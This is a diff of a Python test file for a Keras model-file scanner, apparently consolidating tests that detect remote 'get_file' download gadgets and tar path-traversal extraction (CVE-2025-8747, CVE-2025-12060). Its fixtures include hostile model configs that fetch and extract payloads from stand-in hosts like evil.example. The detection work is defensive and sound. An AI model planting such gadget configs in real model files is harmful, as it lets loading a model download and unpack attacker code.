@@ -5528,301 +5528,177 @@ class TestCVE20258747GetFileGadget:
         cve_issues = [i for i in result.issues if i.details.get("cve_id") == "CVE-2025-8747"]
         assert cve_issues == []
 
-    def test_get_file_with_url_in_args_list_detected(self, tmp_path: Path) -> None:
-        """Config with URL inside args list should also be detected."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "args": ["https://evil.com/payload.bin"],
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
+    def _scan_dense_layer(self, tmp_path: Path, call_config: dict[str, Any]) -> ScanResult:
+        config = _sequential_layer_config("Dense", "dense_1", call_config)
+        return KerasZipScanner().scan(self._make_keras_zip(json.dumps(config), tmp_path))
 
-        cve_issues = [i for i in result.issues if i.details.get("cve_id") == "CVE-2025-8747"]
-        assert len(cve_issues) >= 1, "Should detect get_file + URL in args list as CVE-2025-8747"
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
+    @pytest.mark.parametrize(
+        "call_config",
+        [
+            pytest.param({"fn": "get_file", "args": ["https://evil.com/payload.bin"]}, id="args-list"),
+            pytest.param({"fn": "get_file", "kwargs": {"url": "https://evil.com/payload.bin"}}, id="nested-kwargs"),
+            pytest.param({"fn": "get_file", "url": "https://evil.com/payload.bin#comment-token"}, id="url-fragment"),
+        ],
+    )
+    def test_get_file_url_detects_cve_2025_8747(self, tmp_path: Path, call_config: dict[str, Any]) -> None:
+        result = self._scan_dense_layer(tmp_path, call_config)
+        issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-8747"]
+        assert issues
+        assert issues[0].severity == IssueSeverity.CRITICAL
 
-    def test_get_file_with_url_in_nested_kwargs_detected(self, tmp_path: Path) -> None:
-        """Nested kwargs URL should still be attributed to the get_file invocation."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "kwargs": {"url": "https://evil.com/payload.bin"},
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [i for i in result.issues if i.details.get("cve_id") == "CVE-2025-8747"]
-        assert len(cve_issues) >= 1, "Should detect get_file + URL in nested kwargs as CVE-2025-8747"
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
-
-    def test_get_file_extract_tar_url_detects_cve_2025_12060(self, tmp_path: Path) -> None:
-        """get_file(extract=True) with a remote tar URL should be attributed to CVE-2025-12060."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "url": "https://evil.example/payload.tar.gz",
-                "extract": True,
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
-        details = cve_issues[0].details
+    @pytest.mark.parametrize(
+        ("call_config", "expected_url"),
+        [
+            pytest.param(
+                {"fn": "get_file", "url": "https://evil.example/payload.tar.gz", "extract": True},
+                "https://evil.example/payload.tar.gz",
+                id="tar-url",
+            ),
+            pytest.param(
+                {
+                    "fn": "keras.utils.get_file",
+                    "kwargs": {"origin": "https://evil.example/payload.tgz", "extract": True},
+                },
+                "https://evil.example/payload.tgz",
+                id="kwargs-origin",
+            ),
+            pytest.param(
+                {
+                    "fn": "get_file",
+                    "url": "https://evil.example/download?id=payload",
+                    "extract": True,
+                    "archive_format": "tar",
+                },
+                "https://evil.example/download",
+                id="explicit-tar-format",
+            ),
+            pytest.param(
+                {"fn": "get_file", "url": "https://evil.example/download", "untar": True},
+                "https://evil.example/download",
+                id="untar-without-suffix",
+            ),
+            pytest.param(
+                {
+                    "fn": "keras.utils.get_file",
+                    "kwargs": {"origin": "https://evil.example/payload.tgz#fragment", "extract": True},
+                },
+                "https://evil.example/payload.tgz",
+                id="kwargs-fragment",
+            ),
+            pytest.param(
+                {
+                    "fn": "keras.utils.get_file",
+                    "args": [
+                        "payload.tar.zst",
+                        "https://evil.example/download",
+                        False,
+                        None,
+                        None,
+                        "datasets",
+                        "auto",
+                        True,
+                    ],
+                },
+                "https://evil.example/download",
+                id="positional-extract",
+            ),
+            pytest.param(
+                {
+                    "fn": "keras.utils.get_file",
+                    "args": [
+                        "payload",
+                        "https://evil.example/download?id=payload",
+                        False,
+                        None,
+                        None,
+                        "datasets",
+                        "auto",
+                        True,
+                        "tar",
+                    ],
+                },
+                "https://evil.example/download",
+                id="positional-tar-format",
+            ),
+            pytest.param(
+                {"fn": "get_file", "url": "https://evil.example/payload.bin", "extract": True},
+                "https://evil.example/payload.bin",
+                id="default-auto",
+            ),
+            pytest.param(
+                {
+                    "fn": "get_file",
+                    "origin": "https://evil.example/download",
+                    "extract": True,
+                    "archive_format": "auto",
+                },
+                "https://evil.example/download",
+                id="explicit-auto",
+            ),
+            pytest.param(
+                {
+                    "fn": "get_file",
+                    "origin": "https://evil.example/download",
+                    "extract": True,
+                    "archive_format": ["zip", "tar"],
+                },
+                "https://evil.example/download",
+                id="tar-after-zip",
+            ),
+        ],
+    )
+    def test_get_file_tar_extraction_detects_cve_2025_12060(
+        self, tmp_path: Path, call_config: dict[str, Any], expected_url: str
+    ) -> None:
+        result = self._scan_dense_layer(tmp_path, call_config)
+        issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
+        assert len(issues) == 1
+        assert issues[0].severity == IssueSeverity.CRITICAL
+        details = issues[0].details
         assert details["cvss"] == 8.8
         assert details["cwe"] == "CWE-22"
         assert "remediation" in details
-        assert details["urls"] == ["https://evil.example/payload.tar.gz"]
-
-    def test_get_file_extract_tar_url_in_kwargs_detects_cve_2025_12060(self, tmp_path: Path) -> None:
-        """kwargs.origin plus kwargs.extract=True should be treated as a get_file extraction call."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "keras.utils.get_file",
-                "kwargs": {
-                    "origin": "https://evil.example/payload.tgz",
-                    "extract": True,
-                },
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].details["urls"] == ["https://evil.example/payload.tgz"]
-
-    def test_get_file_extract_tar_archive_format_detects_cve_2025_12060(self, tmp_path: Path) -> None:
-        """Explicit tar archive_format should not rely on a tar-looking URL suffix."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "url": "https://evil.example/download?id=payload",
-                "extract": True,
-                "archive_format": "tar",
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
-        assert cve_issues[0].details["urls"] == ["https://evil.example/download"]
-
-    def test_get_file_named_untar_detects_cve_2025_12060_without_tar_suffix(self, tmp_path: Path) -> None:
-        """Named untar=True should mark a remote get_file URL as tar extraction."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "url": "https://evil.example/download",
-                "untar": True,
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
-        assert cve_issues[0].details["urls"] == ["https://evil.example/download"]
+        assert details["urls"] == [expected_url]
 
     def test_get_file_extract_tar_url_fragment_detects_cve_2025_12060(self, tmp_path: Path) -> None:
-        """URL fragments must not hide tar extraction gadgets from CVE attribution."""
-        scanner = KerasZipScanner()
         archive_url = "https://user:pass@evil.example/payload.tar.gz?token=SECRET#comment-token"
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "url": archive_url,
-                "extract": True,
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
-        details = cve_issues[0].details
+        result = self._scan_dense_layer(tmp_path, {"fn": "get_file", "url": archive_url, "extract": True})
+        issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
+        assert len(issues) == 1
+        assert issues[0].severity == IssueSeverity.CRITICAL
+        details = issues[0].details
         assert details["urls"] == ["https://evil.example/payload.tar.gz"]
         assert "user" not in str(details)
         assert "pass" not in str(details)
         assert "SECRET" not in str(details)
         assert "comment-token" not in str(details)
 
-    def test_get_file_extract_tar_url_fragment_in_kwargs_detects_cve_2025_12060(self, tmp_path: Path) -> None:
-        """kwargs.origin fragments should remain part of the detected archive URL."""
-        scanner = KerasZipScanner()
-        archive_url = "https://evil.example/payload.tgz#fragment"
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "keras.utils.get_file",
-                "kwargs": {
-                    "origin": archive_url,
+    @pytest.mark.parametrize(
+        "call_config",
+        [
+            pytest.param(
+                {"fn": "get_file", "url": "https://evil.example/payload.tar.gz", "extract": False},
+                id="extract-disabled",
+            ),
+            pytest.param(
+                {
+                    "fn": "get_file",
+                    "url": "https://evil.example/payload.tar.gz",
                     "extract": True,
+                    "archive_format": "zip",
                 },
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
-        assert cve_issues[0].details["urls"] == ["https://evil.example/payload.tgz"]
-
-    def test_get_file_positional_extract_tar_url_detects_cve_2025_12060(self, tmp_path: Path) -> None:
-        """Positional extract=True uses the tar-capable default auto format."""
-        scanner = KerasZipScanner()
-        archive_url = "https://evil.example/download"
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "keras.utils.get_file",
-                "args": ["payload.tar.zst", archive_url, False, None, None, "datasets", "auto", True],
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
-        assert cve_issues[0].details["urls"] == [archive_url]
-
-    def test_get_file_positional_tar_archive_format_detects_cve_2025_12060(self, tmp_path: Path) -> None:
-        """Positional archive_format='tar' should not rely on a tar-looking URL suffix."""
-        scanner = KerasZipScanner()
-        archive_url = "https://evil.example/download?id=payload"
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "keras.utils.get_file",
-                "args": ["payload", archive_url, False, None, None, "datasets", "auto", True, "tar"],
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
-        assert cve_issues[0].details["urls"] == ["https://evil.example/download"]
-
-    def test_get_file_tar_url_without_extract_true_no_cve_2025_12060(self, tmp_path: Path) -> None:
-        """Tar URLs are only CVE-2025-12060 when the same get_file call extracts them."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "url": "https://evil.example/payload.tar.gz",
-                "extract": False,
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
+                id="zip-only",
+            ),
+        ],
+    )
+    def test_get_file_download_without_tar_extraction(self, tmp_path: Path, call_config: dict[str, Any]) -> None:
+        result = self._scan_dense_layer(tmp_path, call_config)
         assert not [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
         assert [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-8747"]
-
-    def test_get_file_extract_zip_archive_format_no_cve_2025_12060(self, tmp_path: Path) -> None:
-        """Explicit zip format disables tar extraction even for a tar-looking URL."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "url": "https://evil.example/payload.tar.gz",
-                "extract": True,
-                "archive_format": "zip",
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        assert not [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-8747"]
-
-    def test_get_file_extract_default_auto_detects_generic_url_cve_2025_12060(self, tmp_path: Path) -> None:
-        """Default auto format content-sniffs tar archives regardless of URL suffix."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "url": "https://evil.example/payload.bin",
-                "extract": True,
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].details["urls"] == ["https://evil.example/payload.bin"]
-
-    def test_get_file_extract_explicit_auto_detects_generic_url_cve_2025_12060(self, tmp_path: Path) -> None:
-        """Explicit auto format also enables tar content sniffing."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "origin": "https://evil.example/download",
-                "extract": True,
-                "archive_format": "auto",
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-        assert len(cve_issues) == 1
-        assert cve_issues[0].details["urls"] == ["https://evil.example/download"]
-
-    def test_get_file_extract_tar_in_format_list_detects_cve_2025_12060(self, tmp_path: Path) -> None:
-        """A valid format list may try zip first and then tar."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "origin": "https://evil.example/download",
-                "extract": True,
-                "archive_format": ["zip", "tar"],
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        assert [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
 
     def _assert_get_file_format_without_cve(self, tmp_path: Path, archive_format: Any) -> None:
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
+        result = self._scan_dense_layer(
+            tmp_path,
             {
                 "fn": "get_file",
                 "origin": "https://evil.example/payload.tar.gz",
@@ -5830,7 +5706,6 @@ class TestCVE20258747GetFileGadget:
                 "archive_format": archive_format,
             },
         )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
 
         assert not [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
 
@@ -5860,14 +5735,12 @@ class TestCVE20258747GetFileGadget:
         value: Any,
     ) -> None:
         """Keras uses Python truthiness rather than requiring literal booleans."""
-        scanner = KerasZipScanner()
         call_config: dict[str, Any] = {
             "fn": "get_file",
             "origin": "https://evil.example/download",
             argument: value,
         }
-        config = _sequential_layer_config("Dense", "dense_1", call_config)
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
+        result = self._scan_dense_layer(tmp_path, call_config)
 
         cve_issues = [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
         assert cve_issues
@@ -5908,9 +5781,7 @@ class TestCVE20258747GetFileGadget:
         call_config: dict[str, Any],
     ) -> None:
         """Truthy kwargs and positional values must match Keras extraction behavior."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config("Dense", "dense_1", call_config)
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
+        result = self._scan_dense_layer(tmp_path, call_config)
 
         assert [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
 
@@ -5949,127 +5820,71 @@ class TestCVE20258747GetFileGadget:
         call_config: dict[str, Any],
     ) -> None:
         """False-like extraction values must not create archive-traversal false positives."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config("Dense", "dense_1", call_config)
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
+        result = self._scan_dense_layer(tmp_path, call_config)
 
         assert not [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
         assert [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-8747"]
 
-    def test_get_file_url_valued_kwargs_metadata_is_not_origin(self, tmp_path: Path) -> None:
-        """URL-looking kwargs outside origin/url must not be reported as the downloaded archive."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "kwargs": {
-                    "origin": "/local/model",
-                    "file_hash": "https://docs.example/not-the-origin",
-                    "extract": True,
-                    "archive_format": "tar",
+    @pytest.mark.parametrize(
+        "call_config",
+        [
+            pytest.param(
+                {
+                    "fn": "get_file",
+                    "kwargs": {
+                        "origin": "/local/model",
+                        "file_hash": "https://docs.example/not-the-origin",
+                        "extract": True,
+                        "archive_format": "tar",
+                    },
                 },
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        assert not [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-
-    def test_get_file_url_valued_positional_fname_is_not_origin(self, tmp_path: Path) -> None:
-        """Only positional index 1 is the remote get_file origin."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "args": [
-                    "https://docs.example/not-the-origin",
-                    "/local/model",
-                    False,
-                    None,
-                    None,
-                    "datasets",
-                    "auto",
-                    True,
-                    "tar",
-                ],
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        assert not [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
-
-    def test_get_file_metadata_extract_tar_url_no_cve_2025_12060(self, tmp_path: Path) -> None:
-        """Metadata nested beside get_file should not be mistaken for get_file extraction args."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "metadata": {
-                    "origin": "https://evil.example/payload.tar.gz",
-                    "extract": True,
+                id="url-in-file-hash",
+            ),
+            pytest.param(
+                {
+                    "fn": "get_file",
+                    "args": [
+                        "https://docs.example/not-the-origin",
+                        "/local/model",
+                        False,
+                        None,
+                        None,
+                        "datasets",
+                        "auto",
+                        True,
+                        "tar",
+                    ],
                 },
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
+                id="url-in-positional-fname",
+            ),
+            pytest.param(
+                {"fn": "get_file", "metadata": {"origin": "https://evil.example/payload.tar.gz", "extract": True}},
+                id="metadata-only",
+            ),
+        ],
+    )
+    def test_get_file_url_outside_origin_no_cve_2025_12060(self, tmp_path: Path, call_config: dict[str, Any]) -> None:
+        result = self._scan_dense_layer(tmp_path, call_config)
         assert not [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-12060"]
 
-    def test_get_file_with_nested_metadata_url_not_flagged(self, tmp_path: Path) -> None:
-        """Nested metadata URLs in the same node should not be treated as get_file arguments."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "metadata": {"homepage": "https://example.com/model-docs"},
-                "path": "/local/file.h5",
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [i for i in result.issues if i.details.get("cve_id") == "CVE-2025-8747"]
-        assert cve_issues == [], "Nested metadata URLs should not trigger CVE-2025-8747"
-
-    def test_get_file_with_url_and_comment_token_detected(self, tmp_path: Path) -> None:
-        """Embedded comment tokens in URL strings should not suppress detection."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config(
-            "Dense",
-            "dense_1",
-            {
-                "fn": "get_file",
-                "url": "https://evil.com/payload.bin#comment-token",
-            },
-        )
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-        cve_issues = [i for i in result.issues if i.details.get("cve_id") == "CVE-2025-8747"]
-        assert len(cve_issues) >= 1
-        assert cve_issues[0].severity == IssueSeverity.CRITICAL
-        assert cve_issues[0].details["cve_id"] == "CVE-2025-8747"
-
-    def test_get_file_without_url_no_trigger(self, tmp_path: Path) -> None:
-        """Config with get_file but no URL should NOT trigger."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config("Dense", "dense_1", {"fn": "get_file", "path": "/local/file.h5"})
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [i for i in result.issues if i.details.get("cve_id") == "CVE-2025-8747"]
-        assert len(cve_issues) == 0, "get_file without URL should not trigger"
-
-    def test_no_false_positive_normal_config(self, tmp_path: Path) -> None:
-        """Normal config should not trigger CVE-2025-8747."""
-        scanner = KerasZipScanner()
-        config = _sequential_layer_config("Dense", "dense_1", {"units": 10})
-        result = scanner.scan(self._make_keras_zip(json.dumps(config), tmp_path))
-
-        cve_issues = [i for i in result.issues if i.details.get("cve_id") == "CVE-2025-8747"]
-        assert len(cve_issues) == 0
+    @pytest.mark.parametrize(
+        "call_config",
+        [
+            pytest.param(
+                {
+                    "fn": "get_file",
+                    "metadata": {"homepage": "https://example.com/model-docs"},
+                    "path": "/local/file.h5",
+                },
+                id="nested-metadata",
+            ),
+            pytest.param({"fn": "get_file", "path": "/local/file.h5"}, id="local-only"),
+            pytest.param({"units": 10}, id="normal-dense-layer"),
+        ],
+    )
+    def test_no_get_file_download_no_cve_2025_8747(self, tmp_path: Path, call_config: dict[str, Any]) -> None:
+        result = self._scan_dense_layer(tmp_path, call_config)
+        assert not [issue for issue in result.issues if issue.details.get("cve_id") == "CVE-2025-8747"]
 
     def test_get_file_and_url_in_different_contexts_not_flagged(self, tmp_path: Path) -> None:
         """Keyword co-occurrence across unrelated dicts should not trigger CVE."""
@@ -6166,6 +5981,33 @@ class TestKerasZipConfigTraversalBudget:
         ]
         assert len(budget_checks) == 1
         assert budget_checks[0].details["scan_outcome_reason"] == "keras_zip_config_traversal_depth_exceeded"
+
+    @pytest.mark.parametrize(
+        ("max_items", "expected_fields", "first_limit"),
+        [
+            (2, {"fn": "keras.utils.get_file", "url": "https://example.test/x"}, "item"),
+            (3, {}, "depth"),
+            (4, {"fn": "keras.utils.get_file"}, "depth"),
+        ],
+    )
+    def test_admitted_mapping_at_item_and_depth_limits(
+        self, max_items: int, expected_fields: dict[str, str], first_limit: str
+    ) -> None:
+        scanner = KerasZipScanner({"max_config_traversal_depth": 1, "max_config_traversal_items": max_items})
+        scanner.current_file_path = "bounded.keras"
+        result = ScanResult(scanner_name=scanner.name, scanner=scanner)
+        config = {"x": {"fn": "keras.utils.get_file", "url": "https://example.test/x"}, "overflow": 0}
+
+        projected = scanner._validate_config_traversal_budget(config, result)
+
+        assert projected["x"] == expected_fields
+        depth = "keras_zip_config_traversal_depth_exceeded"
+        items = "keras_zip_config_traversal_item_limit_exceeded"
+        assert result.metadata["scan_outcome_reasons"] == ([items, depth] if first_limit == "item" else [depth, items])
+        depth_check = next(check for check in result.checks if check.name == "Config Traversal Depth Limit")
+        assert depth_check.details["items_seen"] == 2
+        scanner._check_get_file_gadget(config, result)
+        assert any(issue.details.get("cve_id") == "CVE-2025-8747" for issue in result.issues)
 
     def test_depth_boundary_preserves_locally_inspectable_get_file_cve(self, tmp_path: Path) -> None:
         scanner = KerasZipScanner(
